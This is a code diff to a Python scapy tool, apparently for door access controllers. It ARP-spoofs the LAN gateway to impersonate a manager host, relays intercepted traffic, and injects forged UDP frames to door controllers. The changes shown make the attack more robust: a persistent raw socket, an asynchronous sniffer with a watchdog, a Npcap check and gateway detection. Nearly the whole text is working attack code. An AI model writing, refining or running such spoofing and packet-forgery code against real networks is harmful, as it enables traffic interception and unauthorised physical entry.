@@ -26,8 +26,8 @@ from datetime import datetime
 from collections import deque
 
 try:
-    from scapy.all import (conf, get_if_hwaddr, get_if_addr, srp, sendp, sniff,
-                           Ether, ARP, IP, UDP, Raw)
+    from scapy.all import (conf, get_if_hwaddr, get_if_addr, srp, sendp,
+                           AsyncSniffer, Ether, ARP, IP, UDP, Raw)
 except ImportError:
     sys.exit("缺少 scapy，请先执行:  pip install scapy")
 
@@ -43,7 +43,13 @@ WATCH_TIMEOUT = 900                # 最多等多久（秒）
 POISON_EVERY  = 3.0                # ARP 欺骗刷新间隔
 
 HERE = os.path.dirname(os.path.abspath(__file__))
-LOG_PATH = os.path.join(HERE, "auto_open.log")
+# 项目根目录（src/auto_open/ 往上两级）下的 log/
+LOG_DIR = os.path.join(os.path.dirname(os.path.dirname(HERE)), "log")
+LOG_PATH = os.path.join(LOG_DIR, "auto_open.log")
+try:
+    os.makedirs(LOG_DIR, exist_ok=True)
+except Exception:
+    pass
 
 
 def _fix_console():
@@ -62,6 +68,17 @@ def log(msg):
             f.write(line + "\n")
     except Exception:
         pass
+
+
+def check_npcap():
+    """Windows 上抓包/发帧依赖 Npcap，缺失时给出明确提示而不是报晦涩的异常"""
+    if sys.platform != "win32":
+        return True
+    if getattr(conf, "use_pcap", False):
+        return True
+    log("!! 未检测到 Npcap（或未启用 WinPcap 兼容模式），抓包与发帧不可用")
+    log("   请先运行 setup.bat 安装 Npcap，并以管理员身份运行本程序")
+    return False
 
 
 # ---------------- 协议层 ----------------
@@ -133,6 +150,8 @@ class Runner:
         self.prefix = ""
 
         self.mac_cache = {}
+        self.sock = None               # 长连接 L2 套接字
+        self.sock_lock = threading.Lock()
         self.armed = True
         self.done = threading.Event()
         self.queue = deque()
@@ -152,9 +171,29 @@ class Runner:
             return self.mac_cache[ip]
         raise RuntimeError(f"ARP 解析失败: {ip}")
 
+    def lan_gateway(self):
+        """取与本机同网卡的默认网关。
+
+        注意：不能用 route(self.manager) 返回的下一跳——管理机一般与本机同网段，
+        那个下一跳会是 0.0.0.0，而这里要的是路由器的 LAN 口地址。
+        """
+        try:
+            _iface, _ip, gw = conf.route.route("0.0.0.0", dev=self.iface)
+            if gw and gw != "0.0.0.0":
+                return gw
+        except Exception:
+            pass
+        for r in conf.route.routes:
+            if r[3] == self.iface and r[0] == 0 and r[2] not in ("0.0.0.0", self.our_ip):
+                return r[2]
+        for r in conf.route.routes:
+            if r[3] == self.iface and r[2] not in ("0.0.0.0", self.our_ip):
+                return r[2]
+        return None
+
     def resolve(self):
-        r = conf.route.route(self.manager)
-        self.iface = r[0]
+        iface, _src, _gw = conf.route.route(self.manager)
+        self.iface = iface
         self.our_ip = get_if_addr(self.iface)
         self.our_mac = get_if_hwaddr(self.iface).lower()
 
@@ -163,33 +202,56 @@ class Runner:
         self.mgr_mac = self.arp_mac(self.manager)
         log(f"manager  : {self.manager} -> {self.mgr_mac}")
 
-        # 必须取"与管理机同一块网卡"的默认网关，全局默认路由可能是别的网卡
         self.prefix = ".".join(self.our_ip.split(".")[:3]) + "."
-        gw = None
-        for r in conf.route.routes:
-            if r[3] == self.iface and r[0] == 0 and r[2] not in ("0.0.0.0", self.our_ip):
-                gw = r[2]
-                break
-        if gw is None:
-            for r in conf.route.routes:
-                if r[3] == self.iface and r[2] not in ("0.0.0.0", self.our_ip):
-                    gw = r[2]
-                    break
-        if gw and not self.listen_only:
+        gw = None if self.listen_only else self.lan_gateway()
+        if gw:
             self.gw_ip = gw
             self.gw_mac = self.arp_mac(gw)
             log(f"gateway  : {self.gw_ip} -> {self.gw_mac}")
         else:
             log("gateway  : 未启用（listen-only 或未找到同网卡默认网关）")
 
+    # ---------- 发送 ----------
+    def open_sock(self):
+        """建立长连接二层套接字，避免每个包都 open/close 一次 Npcap 句柄"""
+        try:
+            self.sock = conf.L2socket(iface=self.iface)
+            log(f"发送套接字: 已建立（长连接 {self.iface}）")
+        except Exception as e:
+            self.sock = None
+            log(f"!! 建立发送套接字失败: {e}，回退为每包 sendp")
+
+    def send_pkt(self, pkt):
+        if self.sock is not None:
+            try:
+                with self.sock_lock:
+                    self.sock.send(pkt)
+                return
+            except Exception as e:
+                log(f"!! 长连接发送失败，回退 sendp: {e}")
+                with self.sock_lock:
+                    try:
+                        self.sock.close()
+                    except Exception:
+                        pass
+                    self.sock = None
+        sendp(pkt, iface=self.iface, verbose=0)
+
+    def close(self):
+        sock, self.sock = self.sock, None
+        if sock is not None:
+            try:
+                sock.close()
+            except Exception:
+                pass
+
     # ---------- ARP 欺骗 ----------
     def poison_once(self):
         if not self.gw_ip:
             return
-        sendp(Ether(dst=self.gw_mac, src=self.our_mac) /
-              ARP(op=2, hwsrc=self.our_mac, psrc=self.manager,
-                  hwdst=self.gw_mac, pdst=self.gw_ip),
-              iface=self.iface, verbose=0)
+        self.send_pkt(Ether(dst=self.gw_mac, src=self.our_mac) /
+                      ARP(op=2, hwsrc=self.our_mac, psrc=self.manager,
+                          hwdst=self.gw_mac, pdst=self.gw_ip))
 
     def poison_loop(self):
         n = 0
@@ -209,10 +271,9 @@ class Runner:
         log("恢复 ARP ...")
         for _ in range(5):
             try:
-                sendp(Ether(dst=self.gw_mac, src=self.mgr_mac) /
-                      ARP(op=2, hwsrc=self.mgr_mac, psrc=self.manager,
-                          hwdst=self.gw_mac, pdst=self.gw_ip),
-                      iface=self.iface, verbose=0)
+                self.send_pkt(Ether(dst=self.gw_mac, src=self.mgr_mac) /
+                              ARP(op=2, hwsrc=self.mgr_mac, psrc=self.manager,
+                                  hwdst=self.gw_mac, pdst=self.gw_ip))
             except Exception:
                 pass
             time.sleep(0.4)
@@ -227,11 +288,16 @@ class Runner:
                     batch = list(self.queue)
                     self.queue.clear()
             if batch:
-                try:
-                    sendp(batch, iface=self.iface, verbose=0)
-                    self.stats["fwd"] += len(batch)
-                except Exception:
-                    self.stats["drop"] += len(batch)
+                sent = 0
+                for p in batch:
+                    try:
+                        self.send_pkt(p)
+                        sent += 1
+                    except Exception:
+                        break
+                self.stats["fwd"] += sent
+                if sent < len(batch):
+                    self.stats["drop"] += len(batch) - sent
             time.sleep(0.005)
 
     # ---------- 发送 ----------
@@ -253,7 +319,7 @@ class Runner:
                IP(src=self.manager, dst=door_ip) /
                UDP(sport=PORT, dport=PORT) /
                Raw(frame))
-        sendp(pkt, iface=self.iface, verbose=0)
+        self.send_pkt(pkt)
         log(f"TX {label:<4} -> {door_ip}  len={len(frame)}  {hexs(frame)}")
 
     # ---------- 收包 ----------
@@ -332,8 +398,19 @@ class Runner:
         self.done.set()
 
     # ---------- 运行 ----------
+    def watchdog(self, deadline):
+        while not self.done.is_set():
+            if time.time() > deadline:
+                log("等待超时，退出")
+                self.done.set()
+                return
+            self.done.wait(0.5)
+
     def run(self):
+        if not check_npcap():
+            raise RuntimeError("缺少 Npcap")
         self.resolve()
+        self.open_sock()
         if self.gw_ip:
             threading.Thread(target=self.poison_loop, daemon=True).start()
             time.sleep(1.0)
@@ -346,25 +423,32 @@ class Runner:
         log(f"等待呼叫 ... (BPF: {bpf}, 超时 {self.watch_timeout}s)")
 
         deadline = time.time() + self.watch_timeout
+        threading.Thread(target=self.watchdog, args=(deadline,), daemon=True).start()
 
-        def watchdog():
-            while not self.done.is_set():
-                if time.time() > deadline:
-                    log("等待超时，退出")
-                    self.done.set()
-                    return
-                time.sleep(0.5)
-
-        threading.Thread(target=watchdog, daemon=True).start()
+        sniffer = AsyncSniffer(iface=self.iface, filter=bpf,
+                               prn=self.handle, store=False)
         try:
-            sniff(iface=self.iface, filter=bpf, prn=self.handle, store=False,
-                  stop_filter=lambda p: self.done.is_set())
+            sniffer.start()
+            while not self.done.is_set() and sniffer.thread.is_alive():
+                self.done.wait(0.3)          # 停止信号立即生效，无需等下一个包
         except KeyboardInterrupt:
             log("用户中断")
         finally:
             self.done.set()
+            for _ in range(20):              # 等抓包线程进入 running 态，最多 2s
+                if sniffer.running or not sniffer.thread.is_alive():
+                    break
+                time.sleep(0.1)
+            if sniffer.running:
+                try:
+                    sniffer.stop()
+                except Exception:
+                    pass
+            if sniffer.exception is not None:
+                log(f"!! 抓包异常: {sniffer.exception}")
             time.sleep(0.3)
             self.restore()
+            self.close()
             log(f"统计: seen={self.stats['seen']} fwd={self.stats['fwd']} drop={self.stats['drop']}")
 
 
